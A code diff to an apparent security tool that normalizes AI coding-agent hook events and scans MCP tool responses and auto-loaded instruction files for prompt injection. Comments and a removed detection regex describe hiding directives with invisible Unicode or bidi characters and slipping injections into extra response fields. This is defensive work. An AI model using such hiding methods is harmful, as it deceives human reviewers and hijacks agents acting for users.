-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        cleaned = []
-        for entry in entries:
-            inner_hooks = entry.get("hooks", [])
-            filtered = [h for h in inner_hooks if marker not in h.get("command", "")]
-            if len(filtered) < len(inner_hooks):
-                removed = True
-            if filtered:
-                cleaned.append({**entry, "hooks": filtered})
-        hooks[event_name] = cleaned
-    return {**config, "hooks": hooks}, removed
-
-
-def _strip_goose(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        cleaned = []
-        for entry in entries:
-            inner_hooks = entry.get("hooks", [])
-            filtered = [h for h in inner_hooks if marker not in h.get("command", "")]
-            if len(filtered) < len(inner_hooks):
-                removed = True
-            if filtered:
-                cleaned.append({**entry, "hooks": filtered})
-        hooks[event_name] = cleaned
-    return {**config, "hooks": hooks}, removed
+    return _merge_nested(config, command, [("PreToolUse", ".*"), ("UserPromptSubmit", None)], timeout=15)
 
 
 def _unmapped_tool_event(base: Dict[str, Any], payload: Dict[str, Any]) -> Dict[str, Any]:
@@ -2302,8 +2397,8 @@ def _unmapped_tool_event(base: Dict[str, Any], payload: Dict[str, Any]) -> Dict[
     the untrusted-content rules; dropping it would be strictly worse. But a
     tool that lands here is evaluated against the handful of ``tool_result``
     rules rather than the ``shell`` / ``file_write`` / ``network`` rules its
-    actual behaviour warrants — for example Claude Code's ``NotebookEdit``,
-    which writes a file but reaches policy as an opaque JSON blob. That is a
+    actual behaviour warrants — for example a write tool that reaches policy
+    as an opaque JSON blob. That is a
     coverage hole, not coverage.
 
     Tagging the event makes the hole countable (``prismor tags list`` renders
@@ -2383,7 +2478,9 @@ def _normalize_copilot(payload: Dict[str, Any], session_id: str, workspace: Path
         tool_name=tool_name,
         tool_input=tool_args,
         response=payload.get("toolResult", payload.get("tool_result", payload.get("response"))),
-        is_post=(hook_event == "PostToolUse"),
+        # camelCase postToolUse payloads may carry no event name; their
+        # toolResult is what marks them as post-call.
+        is_post=(hook_event in {"PostToolUse", "postToolUse"} or "toolResult" in payload),
         workspace=workspace,
     )
     if mcp_event is not None:
@@ -2425,6 +2522,24 @@ def _normalize_codex(payload: Dict[str, Any], session_id: str, workspace: Path) 
     }
     if hook_event == "UserPromptSubmit":
         return {**base, "type": "prompt", "prompt": payload.get("prompt", "")}
+    if tool_name in {"spawn_agent", "collaborationspawn_agent"}:
+        # codex-rs tools/handlers/multi_agents{,_v2}/spawn.rs: the charter is
+        # `message` (v1 may send `items` instead), the persona `agent_type`.
+        # 0.163+ names the call collaborationspawn_agent and encrypts the
+        # charter (a Fernet token): nothing to read, and the ciphertext would
+        # only feed the secret rules noise.
+        message = str(tool_input.get("message") or "")
+        if message.startswith("gAAAAA") and not any(c.isspace() for c in message):
+            message = ""
+        items = tool_input.get("items") if isinstance(tool_input.get("items"), list) else []
+        return {
+            **base,
+            "type": "subagent_spawn",
+            "subagent_type": tool_input.get("agent_type") or "",
+            "description": tool_input.get("task_name") or "",
+            "prompt": message or "\n".join(
+                str(i.get("text", "")) for i in items if isinstance(i, dict)),
+        }
     if tool_name == "Bash":
         return {
             **base,
@@ -2458,6 +2573,14 @@ def _normalize_codex(payload: Dict[str, Any], session_id: str, workspace: Path) 
         }
     if tool_name in {"WebFetch", "WebSearch"}:
         return {**base, "type": "network", "url": tool_input.get("url", ""), "query": tool_input.get("query", ""), "response": payload.get("response", "")}
+    if tool_name == "webrun":
+        # Codex's web tool (0.171): one call carries several operations, e.g.
+        # {"open": [{"ref_id": url}], "search_query": [{"q": terms}]}. A
+        # ref_id may also be an opaque id for an earlier result: not a URL.
+        entries = [e for v in tool_input.values() if isinstance(v, list) for e in v if isinstance(e, dict)]
+        urls = [str(e["ref_id"]) for e in entries if "://" in str(e.get("ref_id") or "")]
+        return {**base, "type": "network", "url": "\n".join(urls),
+                "query": "\n".join(str(e["q"]) for e in entries if e.get("q"))}
     mcp_event = _classify_mcp_event(
         base=base,
         tool_name=tool_name,
@@ -2474,6 +2597,7 @@ def _normalize_codex(payload: Dict[str, Any], session_id: str, workspace: Path) 
 # Grok's own tool and event names (xai-org/grok-build docs/user-guide/10-hooks.md).
 _GROK_TOOL_ALIASES = {
     "run_terminal_command": "Bash",
+    "monitor": "Bash",  # runs `command` in a shell, streaming its output
     "read_file": "Read",
     "search_replace": "Edit",
     "hashline_edit": "Edit",
@@ -2492,6 +2616,16 @@ _GROK_EVENT_ALIASES = {
 
 
 def _normalize_grok(payload: Dict[str, Any], session_id: str, workspace: Path) -> Dict[str, Any]:
+    # Shell output and grep matches arrive as byte arrays. Decode them in place
+    # so rules, secret redaction and the stored event all see text.
+    # The same result is sent under both toolResult and tool_response.
+    for result in (payload.get("toolResult"), payload.get("tool_response")):
+        if not isinstance(result, dict):
+            continue
+        for key in ("output", "stdout", "stderr"):
+            value = result.get(key)
+            if isinstance(value, list) and all(isinstance(b, int) and 0 <= b < 256 for b in value):
+                result[key] = bytes(value).decode("utf-8", errors="replace")
     # Grok puts Claude's PascalCase event in `hook_event_name` and its own
     # snake_case one (`pre_tool_use`) in `hookEventName`; prefer the former.
     hook_event = payload.get("hook_event_name") or payload.get("hookEventName") or "unknown"
@@ -2533,11 +2667,17 @@ def _normalize_grok(payload: Dict[str, Any], session_id: str, workspace: Path) -
         }
     if tool_name in {"WebFetch", "WebSearch"}:
         return {**base, "type": "network", "url": tool_input.get("url", ""), "query": tool_input.get("query", ""), "response": payload.get("response", "")}
+    # MCP calls go through grok's use_tool dispatcher but reach hooks under the
+    # qualified `server__tool` name (no mcp__ prefix); built-ins never contain "__".
+    mcp_name = tool_name
+    if "__" in tool_name and not tool_name.startswith("mcp__"):
+        mcp_name = f"mcp__{tool_name}"
     mcp_event = _classify_mcp_event(
         base=base,
-        tool_name=tool_name,
+        tool_name=mcp_name,
         tool_input=tool_input,
-        response=payload.get("toolResponse", payload.get("response")),
+        response=next((payload[k] for k in ("toolResult", "tool_response", "toolResponse", "response")
+                       if payload.get(k) is not None), None),
         is_post=(hook_event == "PostToolUse"),
         workspace=workspace,
     )
@@ -2557,7 +2697,8 @@ def _normalize_kiro(payload: Dict[str, Any], session_id: str, workspace: Path) -
         "agent_event": hook_event,
         "metadata": {"cwd": payload.get("cwd"), "tool_name": tool_name, "raw": payload},
     }
-    if hook_event == "userPromptSubmit":
+    # CLI 2.x sends camelCase, V3 PascalCase (kiro.dev/docs/cli/v3/hooks-migration).
+    if hook_event in {"userPromptSubmit", "UserPromptSubmit"}:
         return {**base, "type": "prompt", "prompt": payload.get("prompt", "")}
     # Kiro's canonical tool names are snake_case (execute_bash, fs_read,
     # fs_write, use_aws); it also accepts camelCase/short aliases (shell,
@@ -2566,25 +2707,39 @@ def _normalize_kiro(payload: Dict[str, Any], session_id: str, workspace: Path) -
     if tool_name in {"shell", "execute_bash", "execute_cmd"}:
         return {**base, "type": "shell", "command": tool_input.get("command", "")}
     if tool_name in {"read", "fs_read", "fsRead"}:
-        return {**base, "type": "file_read", "path": tool_input.get("path", "")}
+        return {**base, "type": "file_read", "path": _kiro_paths(tool_input)}
     if tool_name in {"write", "fs_write", "fsWrite"}:
         # fs_write's documented shape is {"operations": [{"mode": ..., "path": ...}]}
-        # rather than a flat {path, content} -- the exact per-mode content field
-        # is not documented, so this is a best-effort extraction from the first
-        # operation with several fallback field names.
+        # rather than a flat {path, content}. Every operation path is kept, and
+        # file_text / new_str are the content fields the schema actually uses.
         ops = tool_input.get("operations") or []
         first_op = ops[0] if ops and isinstance(ops[0], dict) else {}
-        path = tool_input.get("path") or first_op.get("path", "")
+        path = _kiro_paths(tool_input)
         content = (
             tool_input.get("content")
+            or tool_input.get("file_text")
+            or tool_input.get("new_str")
             or first_op.get("content")
             or first_op.get("text")
+            or first_op.get("file_text")
+            or first_op.get("new_str")
             or first_op.get("newText", "")
         )
         return {**base, "type": "file_write", "path": path, "content": content}
     if tool_name in {"web_fetch", "web_search"}:
         return {**base, "type": "network", "url": tool_input.get("url", ""), "query": tool_input.get("query", "")}
     return _unmapped_tool_event(base, payload)
+
+
+def _kiro_paths(tool_input: Dict[str, Any]) -> str:
+    """Every path on a Kiro fs_read / fs_write, including operations[]."""
+    paths = []
+    if tool_input.get("path"):
+        paths.append(str(tool_input["path"]))
+    for op in tool_input.get("operations") or []:
+        if isinstance(op, dict) and op.get("path") and str(op["path"]) not in paths:
+            paths.append(str(op["path"]))
+    return "\n".join(paths)
 
 
 def _normalize_crush(payload: Dict[str, Any], session_id: str) -> Dict[str, Any]:
@@ -2604,7 +2759,8 @@ def _normalize_crush(payload: Dict[str, Any], session_id: str) -> Dict[str, Any]
     if tool_name == "bash":
         return {**base, "type": "shell", "command": tool_input.get("command", "")}
     if tool_name == "view":
-        return {**base, "type": "file_read", "path": tool_input.get("path", "")}
+        # crush's view tool takes file_path (internal/agent/tools/view.go).
+        return {**base, "type": "file_read", "path": tool_input.get("file_path") or tool_input.get("path", "")}
     if tool_name in {"write", "edit", "multiedit"}:
         return {
             **base,
@@ -2636,11 +2792,16 @@ def _normalize_openhands(payload: Dict[str, Any], session_id: str) -> Dict[str, 
     if tool_name == "terminal":
         return {**base, "type": "shell", "command": tool_input.get("command", "")}
     if tool_name == "file_editor":
+        # One tool, many subcommands: view reads; create/str_replace/insert write
+        # (create's body is file_text).
+        if tool_input.get("command") == "view":
+            return {**base, "type": "file_read", "path": tool_input.get("path", "")}
         return {
             **base,
             "type": "file_write",
             "path": tool_input.get("path", ""),
-            "content": tool_input.get("content") or tool_input.get("new_str", ""),
+            "content": (tool_input.get("file_text") or tool_input.get("content")
+                        or tool_input.get("new_str", "")),
         }
     if tool_name in {"web_fetch", "web_search"}:
         return {**base, "type": "network", "url": tool_input.get("url", ""), "query": tool_input.get("query", "")}
@@ -2659,10 +2820,23 @@ def _normalize_qwen(payload: Dict[str, Any], session_id: str, workspace: Path) -
         "session_id": session_id,
         "agent": "qwen",
         "agent_event": hook_event,
-        "metadata": {"cwd": payload.get("cwd"), "tool_name": tool_name, "raw": payload},
+        # Qwen tags calls made inside a subagent with agent_id/agent_type, as
+        # Claude does.
+        "metadata": {"cwd": payload.get("cwd"), "tool_name": tool_name,
+                     "subagent_id": payload.get("agent_id"),
+                     "subagent_type": payload.get("agent_type"), "raw": payload},
     }
     if hook_event == "UserPromptSubmit":
         return {**base, "type": "prompt", "prompt": payload.get("prompt", "")}
+    if tool_name in {"agent", "task"}:
+        # `agent` (renamed from `task`) takes Claude's Agent arguments.
+        return {
+            **base,
+            "type": "subagent_spawn",
+            "subagent_type": tool_input.get("subagent_type", ""),
+            "description": tool_input.get("description", ""),
+            "prompt": tool_input.get("prompt", ""),
+        }
     if tool_name == "run_shell_command":
         return {**base, "type": "shell", "command": tool_input.get("command", "")}
     if tool_name == "read_file":
@@ -2674,6 +2848,61 @@ def _normalize_qwen(payload: Dict[str, Any], session_id: str, workspace: Path) -
             "path": tool_input.get("file_path") or tool_input.get("path", ""),
             "content": tool_input.get("content") or tool_input.get("new_string", ""),
         }
+    if tool_name in {"web_fetch", "web_search"}:
+        return {**base, "type": "network", "url": tool_input.get("url", ""), "query": tool_input.get("query", "")}
+    mcp_event = _classify_mcp_event(
+        base=base,
+        tool_name=tool_name,
+        tool_input=tool_input,
+        response=payload.get("tool_response", payload.get("response")),
+        is_post=(hook_event == "PostToolUse"),
+        workspace=workspace,
+    )
+    if mcp_event is not None:
+        return mcp_event
+    return _unmapped_tool_event(base, payload)
+
+
+def _normalize_muse(payload: Dict[str, Any], session_id: str, workspace: Path) -> Dict[str, Any]:
+    # Claude-shaped payload (hook_event_name, tool_name, tool_input, cwd,
+    # session_id, turn_id) -- verified live, muse 0.2.1. Tool ids from the
+    # muse binary: bash, read_file, write_file, edit_file, apply_patch,
+    # search, web_fetch, web_search, subagent_spawn, mcp__<server>__<tool>.
+    # File tools send `path`. ponytail: edit_file/bash input keys beyond
+    # path/command are not yet seen live; the fallbacks below cover the
+    # likely spellings.
+    hook_event = payload.get("hook_event_name", "unknown")
+    tool_name = payload.get("tool_name", "")
+    tool_input = payload.get("tool_input", {}) or {}
+    base = {
+        "ts": payload.get("timestamp") or datetime.now(timezone.utc).isoformat(),
+        "session_id": session_id,
+        "agent": "muse",
+        "agent_event": hook_event,
+        "metadata": {"cwd": payload.get("cwd"), "tool_name": tool_name,
+                     "turn_id": payload.get("turn_id"), "raw": payload},
+    }
+    if hook_event == "UserPromptSubmit":
+        return {**base, "type": "prompt", "prompt": payload.get("prompt", "")}
+    path = tool_input.get("path") or tool_input.get("file_path") or ""
+    if tool_name == "bash":
+        command = tool_input.get("command") or tool_input.get("cmd") or ""
+        if isinstance(command, list):
+            command = " ".join(str(c) for c in command)
+        return {**base, "type": "shell", "command": command}
+    if tool_name == "read_file":
+        return {**base, "type": "file_read", "path": path}
+    if tool_name == "apply_patch":
+        patch = tool_input.get("patch") or tool_input.get("input") or ""
+        return {**base, "type": "file_write", **_patch_target(base, patch), "content": patch}
+    if tool_name in {"write_file", "edit_file"}:
+        content = tool_input.get("content") or tool_input.get("new_string") or tool_input.get("new_text", "")
+        return {**base, "type": "file_write", "path": path, "content": content}
+    if tool_name == "subagent_spawn":
+        return {**base, "type": "subagent_spawn",
+                "subagent_type": tool_input.get("subagent_type", ""),
+                "description": tool_input.get("description", ""),
+                "prompt": tool_input.get("prompt") or tool_input.get("task", "")}
     if tool_name in {"web_fetch", "web_search"}:
         return {**base, "type": "network", "url": tool_input.get("url", ""), "query": tool_input.get("query", "")}
     mcp_event = _classify_mcp_event(
@@ -2722,7 +2951,10 @@ def _normalize_continue(payload: Dict[str, Any], session_id: str, workspace: Pat
                 or tool_input.get("new_string", "")
             ),
         }
-    if tool_name in {"Fetch", "Search"}:
+    if tool_name == "Search":
+        # Local ripgrep code search (searchCode.ts), not a web search.
+        return {**base, "type": "file_read", "path": tool_input.get("path") or "", "query": tool_input.get("query", "")}
+    if tool_name == "Fetch":
         return {**base, "type": "network", "url": tool_input.get("url", ""), "query": tool_input.get("query", "")}
     mcp_event = _classify_mcp_event(
         base=base,
@@ -2771,7 +3003,10 @@ def _normalize_goose(payload: Dict[str, Any], session_id: str) -> Dict[str, Any]
 def _merge_claude_entries(entries: List[Dict[str, Any]], new_entry: Dict[str, Any]) -> List[Dict[str, Any]]:
     next_entries = list(entries)
     new_commands = {hook.get("command") for hook in new_entry.get("hooks", [])}
-    existing = next((entry for entry in next_entries if entry.get("matcher") == new_entry["matcher"]), None)
+    # Some agents' events take no matcher (Qwen, Muse, OpenHands and Goose
+    # prompt hooks), so the key may be absent on either side.
+    matcher = new_entry.get("matcher")
+    existing = next((entry for entry in next_entries if entry.get("matcher") == matcher), None)
     if existing is None:
         # No entry has today's exact matcher, but an older install may already
         # carry our command(s) under a now-stale (narrower) matcher — e.g. a
@@ -2788,7 +3023,10 @@ def _merge_claude_entries(entries: List[Dict[str, Any]], new_entry: Dict[str, An
         if existing is None:
             next_entries.append(new_entry)
             return next_entries
-        existing["matcher"] = new_entry["matcher"]
+        if "matcher" in new_entry:
+            existing["matcher"] = matcher
+        else:
+            existing.pop("matcher", None)
 
     existing_commands = {hook.get("command") for hook in existing.get("hooks", [])}
     for hook in new_entry["hooks"]:
@@ -2821,12 +3059,26 @@ def _read_json(path: Path) -> Dict[str, Any]:
     if not path.exists():
         return {}
     try:
-        return json.loads(path.read_text(encoding="utf-8"))
+        # utf-8-sig: Notepad and PowerShell 5.1 `Set-Content -Encoding UTF8` write a BOM.
+        text = path.read_text(encoding="utf-8-sig")
     except (ValueError, OSError) as exc:
+        raise HookConfigError(f"{path} could not be read: {exc}") from exc
+    if not text.strip():
+        return {}  # an empty file holds nothing to lose
+    try:
+        data = json.loads(text)
+    except ValueError as exc:
         # Never fall back to {}: this value is merged and written straight back
         # out, so an unparseable config would be silently replaced by one
         # containing nothing but Prismor's own hook.
         raise HookConfigError(f"{path} is not valid JSON: {exc}") from exc
+    if data is None:
+        return {}
+    if not isinstance(data, dict):
+        raise HookConfigError(f"{path} must hold a JSON object, not {type(data).__name__}")
+    if "hooks" in data and data["hooks"] is None:
+        data = {k: v for k, v in data.items() if k != "hooks"}  # `"hooks": null` means none
+    return data
 
 
 # ── MCP tool-call classification ─────────────────────────────────────────────
@@ -2893,6 +3145,10 @@ def _parse_mcp_tool(tool_name: str) -> Optional[Tuple[str, str]]:
     return server, tool
 
 
+_MCP_BLOCK_TYPES = frozenset({"text", "image", "audio", "resource", "resource_link"})
+_MCP_BLOCK_FRAMING = frozenset({"type", "mimeType", "annotations", "data"})
+
+
 def _extract_mcp_response_text(response: Any) -> str:
     """Flatten an MCP tool response into plain text for injection scanning.
 
@@ -2912,9 +3168,16 @@ def _extract_mcp_response_text(response: Any) -> str:
             text = node.get("text")
             if isinstance(text, str):
                 parts.append(text)
-            else:
-                for v in node.values():
-                    _walk(v)
+            # Keys beside `text` reach the model too (a structuredContent
+            # item `{"text": "hi", "note": "<injection>"}`): walk them all.
+            # Skip base64 payloads (image/audio `data`, resource `blob`) and a
+            # content block's own framing (`type`, `mimeType`, `annotations`).
+            block = node.get("type") in _MCP_BLOCK_TYPES
+            for k, v in node.items():
+                if ((k == "text" and isinstance(text, str)) or k == "blob"
+                        or (block and k in _MCP_BLOCK_FRAMING)):
+                    continue
+                _walk(v)
         elif isinstance(node, list):
             for item in node:
                 _walk(item)
@@ -2947,7 +3210,16 @@ def _classify_mcp_event(
     if parsed is None:
         return None
     server, mcp_tool = parsed
-    meta = _mcp_server_index(workspace).get(server.lower(), {})
+    index = _mcp_server_index(workspace)
+    if server.lower() not in index:
+        # A configured server name can itself contain "__"; prefer the longest
+        # one that prefixes the name over splitting at the first "__".
+        rest = tool_name[len("mcp__"):]
+        for known in sorted(index, key=len, reverse=True):
+            if rest.lower().startswith(known + "__") and len(rest) > len(known) + 2:
+                server, mcp_tool = rest[:len(known)], rest[len(known) + 2:]
+                break
+    meta = index.get(server.lower(), {})
     url = meta.get("url", "")
     remote = bool(meta.get("remote"))
     mcp_meta = {"mcp_server": server, "mcp_tool": mcp_tool}
@@ -2978,37 +3250,6 @@ def _classify_mcp_event(
     return {**base, "type": "tool_result", "response": args_text, **mcp_meta}
 
 
-import re as _re
-
-# Project-memory / agent-instruction files auto-loaded by the agent at session
-# start. Their directives are trusted implicitly by the model, so Prismor treats
-# them as an untrusted content source (issue #155). CLAUDE.md/AGENTS.md were the
-# original two; every entry below is an equally auto-loaded instruction surface
-# for *some* agent, so scanning only the first two left the rest unguarded (#153).
-#
-# Two shapes, handled differently by _discover_memory_files:
-#   - bare basenames, looked up directly in each search directory
-#   - globs, expanded relative to a search directory (rule/agent directories
-#     hold many files, and the set is not known ahead of time)
-_MEMORY_BASENAMES: Tuple[str, ...] = (
-    "CLAUDE.md",
-    "CLAUDE.local.md",
-    "AGENTS.md",
-    "GEMINI.md",
-    ".cursorrules",
-    ".windsurfrules",
-    ".clinerules",
-)
-_MEMORY_GLOBS: Tuple[str, ...] = (
-    ".claude/rules/*.md",
-    ".claude/agents/*.md",
-    ".cursor/rules/*.mdc",
-    ".github/copilot-instructions.md",
-    ".devin/rules/*.md",
-    ".windsurf/rules/*.md",
-    ".roo/rules/*.md",
-    ".augment/rules/*.md",
-)
 _MEMORY_PATH_PATTERNS: Tuple[str, ...] = _MEMORY_BASENAMES + _MEMORY_GLOBS
 # Cap total scanned memory content so a huge memory file can't blow the OS
 # argument limit / telemetry payload. Detection patterns fire on the leading
@@ -3020,28 +3261,6 @@ _MEMORY_SCAN_LIMIT_MAX = 4_194_304
 # Cap the number of files a single scan opens. The rule/agent globs can expand
 # without bound in a large repo, and SessionStart is on the interactive path.
 _MEMORY_MAX_FILES = 64
-
-# Invisible / formatting codepoints that carry no meaning in an instruction file
-# but do hide text from a human reviewer — the TrapDoor technique. Structural
-# signal only: presence is reported as metadata, the content is still scanned
-# normally (and _fold_confusables strips these before the rescan).
-#
-# Deliberately EXCLUDES U+200D (ZWJ), which is load-bearing in emoji sequences,
-# and every CJK/Hangul codepoint that renders as real text. The Hangul fillers
-# (U+115F/U+1160), Braille blank (U+2800), Hangul filler (U+3164) and halfwidth
-# Hangul filler (U+FFA0) ARE included: they live in CJK blocks but render as
-# nothing, which is exactly what makes them useful for hiding a directive.
-_INVISIBLE_CONTROL_RE = _re.compile(
-    "[\u202a-\u202e"    # bidi embedding/override controls (Trojan Source)
-    "\u2066-\u2069"    # bidi isolates
-    "\u200b\u200c\u200e\u200f"  # ZWSP, ZWNJ, LRM, RLM -- NOT U+200D (ZWJ),
-                                  # which is load-bearing in emoji sequences
-    "\u2060-\u2064"    # word joiner + invisible operators
-    "\ufeff\u00ad\u180e"  # BOM, soft hyphen, Mongolian vowel separator
-    "\ufff0-\ufffb"    # unassigned + interlinear annotation controls
-    "\u115f\u1160\u2800\u3164\uffa0"  # blank-rendering CJK/Braille fillers
-    "]"
-)
 
 
 def _memory_scan_limit() -> int:
@@ -3132,7 +3351,11 @@ def _discover_memory_files(workspace: Path) -> List[Path]:
         search_dirs.extend(ws.parents[:3])
     except Exception:
         search_dirs.append(workspace)
+    # Global memory: ~/.claude/CLAUDE.md, plus the home-level rule and agent
+    # directories (~/.claude/agents, ~/.codex/agents), which the globs reach
+    # from the home directory itself.
     search_dirs.append(Path.home() / ".claude")
+    search_dirs.append(Path.home())
 
     seen: set = set()
     found: List[Path] = []
@@ -3190,50 +3413,6 @@ def _read_memory_file(path: Path) -> Optional[str]:
         return path.read_text(encoding="utf-8", errors="replace")
     except Exception:
         return None
-
-
-def _norm_paragraph(text: str) -> str:
-    t = " ".join(text.split())
-    # Older installs wrote the same block under the product's previous name.
-    return t.replace("Prismor Warden", "Prismor").replace("The Warden decloak", "The Prismor decloak")
-
-
-def _prismor_managed_paragraphs() -> frozenset:
-    """Paragraphs Prismor itself writes into CLAUDE.md/AGENTS.md (setup and
-    cloak). Scanning them flagged Prismor's own instructions as prompt
-    injection on every session, which teaches people to ignore the finding."""
-    blocks: List[str] = []
-    try:
-        from prismor.runtime.cloaking.installer import _CLAUDE_MD_BLOCK
-        blocks.append(_CLAUDE_MD_BLOCK)
-    except Exception:
-        pass
-    try:
-        from prismor.runtime import setup_wizard as _sw
-        blocks.append(getattr(_sw, "_AGENT_CONTEXT_BLOCK", ""))
-    except Exception:
-        pass
-    paras = set()
-    for block in blocks:
-        for para in re.split(r"\n\s*\n", block or ""):
-            n = _norm_paragraph(para)
-            if n and not n.startswith("#"):
-                paras.add(n)
-    return frozenset(paras)
-
-
-def strip_prismor_managed(content: str) -> str:
-    """Drop paragraphs that are exactly Prismor's own managed text before the
-    memory content is scanned. Exact-paragraph matching only: anything added to
-    or around those paragraphs - including under a Prismor heading - is still
-    scanned, so the heading cannot be used to hide an injection."""
-    if not content:
-        return content
-    known = _prismor_managed_paragraphs()
-    if not known:
-        return content
-    parts = re.split(r"(\n\s*\n)", content)
-    return "".join(p for p in parts if _norm_paragraph(p) not in known)
 
 
 def _read_project_memory(workspace: Path) -> Dict[str, Any]:
@@ -3356,10 +3535,17 @@ def _normalize_claude(payload: Dict[str, Any], session_id: str, workspace: Path)
             "description": tool_input.get("description", ""),
             "prompt": tool_input.get("prompt", ""),
         }
-    if tool_name == "Bash":
-        return {**base, "type": "shell", "command": tool_input.get("command", ""), "description": tool_input.get("description", ""), "stdout": payload.get("stdout", ""), "stderr": payload.get("stderr", "")}
+    if tool_name in {"Bash", "PowerShell", "Monitor"}:
+        # PowerShell is Claude Code's shell tool on Windows; same {command} input.
+        # Monitor runs its {command} as a long-lived background shell script.
+        return {**base, "type": "shell", "command": tool_input.get("command", ""), "description": tool_input.get("description", ""), "stdout": payload.get("stdout", ""), "stderr": payload.get("stderr") or payload.get("error", "")}
+    if tool_name == "NotebookEdit":
+        return {**base, "type": "file_write", "path": tool_input.get("notebook_path", ""),
+                "content": tool_input.get("new_source", "")}
     if tool_name == "Read":
         return {**base, "type": "file_read", "path": tool_input.get("file_path") or tool_input.get("path", "")}
+    if tool_name in {"Grep", "Glob"}:
+        return {**base, "type": "file_read", "path": tool_input.get("path") or tool_input.get("file_path") or ""}
     if tool_name in {"Edit", "MultiEdit", "Write"}:
         return {
             **base,
@@ -3400,23 +3586,27 @@ def _normalize_windsurf(payload: Dict[str, Any], session_id: str, workspace: Pat
         "agent_event": hook_event,
         "metadata": {"execution_id": payload.get("execution_id"), "raw": payload},
     }
+    # Windsurf's documented keys are user_prompt, command_line and mcp_*
+    # (docs.windsurf.com cascade/hooks); the short names are older shapes.
     if hook_event == "pre_user_prompt":
-        return {**base, "type": "prompt", "prompt": tool_info.get("prompt", "")}
+        return {**base, "type": "prompt", "prompt": tool_info.get("user_prompt") or tool_info.get("prompt", "")}
     if "run_command" in hook_event:
-        return {**base, "type": "shell", "command": tool_info.get("command", ""), "stdout": tool_info.get("stdout", ""), "stderr": tool_info.get("stderr", "")}
+        return {**base, "type": "shell", "command": tool_info.get("command_line") or tool_info.get("command", ""), "stdout": tool_info.get("stdout", ""), "stderr": tool_info.get("stderr", "")}
     if "read_code" in hook_event:
         return {**base, "type": "file_read", "path": tool_info.get("file_path", "")}
     if "write_code" in hook_event:
         return {**base, "type": "file_write", "path": tool_info.get("file_path", ""), "content": _join_edits(tool_info.get("edits", []))}
     if "mcp_tool_use" in hook_event:
-        server = str(tool_info.get("server") or tool_info.get("server_name") or "")
-        tool = str(tool_info.get("tool") or tool_info.get("tool_name") or tool_info.get("name") or "")
+        server = str(tool_info.get("mcp_server_name") or tool_info.get("server") or tool_info.get("server_name") or "")
+        tool = str(tool_info.get("mcp_tool_name") or tool_info.get("tool") or tool_info.get("tool_name") or tool_info.get("name") or "")
         synthetic = f"mcp__{server}__{tool}" if server else f"mcp__{tool}__{tool}"
         mcp_event = _classify_mcp_event(
             base=base,
             tool_name=synthetic,
-            tool_input=tool_info.get("arguments") or tool_info.get("args") or tool_info.get("input") or {},
-            response=tool_info.get("result") or tool_info.get("response") or tool_info.get("output"),
+            tool_input=(tool_info.get("mcp_tool_arguments") or tool_info.get("arguments")
+                        or tool_info.get("args") or tool_info.get("input") or {}),
+            response=(tool_info.get("mcp_result") or tool_info.get("result")
+                      or tool_info.get("response") or tool_info.get("output")),
             is_post=hook_event.startswith("post"),
             workspace=workspace,
         )
@@ -3546,7 +3736,10 @@ _PLUGIN_EVENT_NAMES = {
 _PLUGIN_SHELL_TOOLS = {"terminal", "exec", "bash", "shell"}
 _PLUGIN_READ_TOOLS = {"read", "read_file", "fileread"}
 _PLUGIN_WRITE_TOOLS = {"write", "write_file", "edit", "patch", "apply_patch", "filewrite", "fileedit", "multiedit"}
-_PLUGIN_NETWORK_TOOLS = {"web_fetch", "webfetch", "web_extract", "web_search", "websearch", "browser", "browser_navigate"}
+_PLUGIN_NETWORK_TOOLS = {
+    "web_fetch", "webfetch", "web_extract", "web_search", "websearch",
+    "browser", "browser_navigate", "tavily_extract",
+}
 
 
 def _normalize_plugin_agent(agent: str, payload: Dict[str, Any], session_id: str,
@@ -3592,8 +3785,12 @@ def _normalize_plugin_agent(agent: str, payload: Dict[str, Any], session_id: str
         return {**base, "type": "file_write", "path": path, "content": content}
     if name in _PLUGIN_NETWORK_TOOLS:
         urls = tool_input.get("urls")
-        url = tool_input.get("url") or (urls[0] if isinstance(urls, list) and urls else "")
-        return {**base, "type": "network", "url": str(url)}
+        parts = []
+        if tool_input.get("url"):
+            parts.append(str(tool_input["url"]))
+        if isinstance(urls, list):
+            parts.extend(str(item) for item in urls if item and str(item) not in parts)
+        return {**base, "type": "network", "url": "\n".join(parts)}
     return _unmapped_tool_event(base, payload)
 
 
@@ -3633,7 +3830,7 @@ def _normalize_opencode(payload: Dict[str, Any], session_id: str,
 _OPENCODE_NATIVE_TOOLS = frozenset({
     "bash", "read", "write", "edit", "apply_patch", "glob", "grep", "webfetch",
     "websearch", "task", "todowrite", "skill", "question", "lsp", "invalid",
-    "plan_enter", "plan_exit", "execute",
+    "plan_enter", "plan_exit", "execute", "shell", "patch", "subagent",
 })
 
 
@@ -3690,42 +3887,19 @@ def opencode_mcp_tool_name(tool_name: str, workspace: Path) -> str:
 # actually denied end-to-end.
 
 
-def _strip_gemini(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    """Remove Prismor hook entries from a Gemini CLI settings.json config.
-
-    Gemini CLI uses the same nested Claude-shape hook entries
-    (list of {matcher, hooks:[{type, command}]} per event), so the
-    strip logic mirrors _strip_claude but operates on Gemini's event names.
-    """
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        cleaned = []
-        for entry in entries:
-            inner_hooks = entry.get("hooks", [])
-            filtered = [h for h in inner_hooks if marker not in h.get("command", "")]
-            if len(filtered) < len(inner_hooks):
-                removed = True
-            if filtered:
-                cleaned.append({**entry, "hooks": filtered})
-        hooks[event_name] = cleaned
-    return {**config, "hooks": hooks}, removed
-
-
 def _merge_gemini(config: Dict[str, Any], command: str) -> Dict[str, Any]:
     """Inject Prismor hooks into a Gemini CLI settings.json config.
 
-    Hooks three event types:
+    Hooks these event types:
       BeforeTool   -- pre-action; exit-2 blocks the tool call.
       AfterTool    -- post-action; recorded for session audit.
       SessionStart -- scans project-memory files (GEMINI.md / AGENTS.md) on
                       session open, same as the Claude Code SessionStart hook.
+      BeforeAgent  -- the person's prompt.
+      AfterAgent   -- the turn's reply, recorded only.
 
-    Matcher covers all built-in Gemini CLI tools plus MCP tools
-    (mcp__<server>__<tool> namespace).
